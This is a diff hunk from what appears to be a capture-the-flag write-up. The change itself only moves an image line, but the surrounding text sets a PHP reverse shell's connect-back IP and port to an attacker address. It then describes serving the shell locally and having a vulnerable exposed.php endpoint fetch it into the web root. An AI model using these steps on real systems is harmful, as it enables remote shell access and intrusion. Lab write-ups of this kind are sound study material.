@@ -59,14 +59,14 @@ Two interesting hits: a writable `uploads/` directory and an `exposed.php` endpo
 ```
 
 Edited the connect-back parameters:
-![](images/4.png)
+
 ```php
 $ip = '10.10.14.203';  // attacker IP
 $port = 369;
 ```
 
 ### Delivering it through `exposed.php`
-
+![](images/4.png)
 Hosted the shell locally (`python3 -m http.server 8000`) and had the vulnerable endpoint fetch it into the web root:
 
 ```
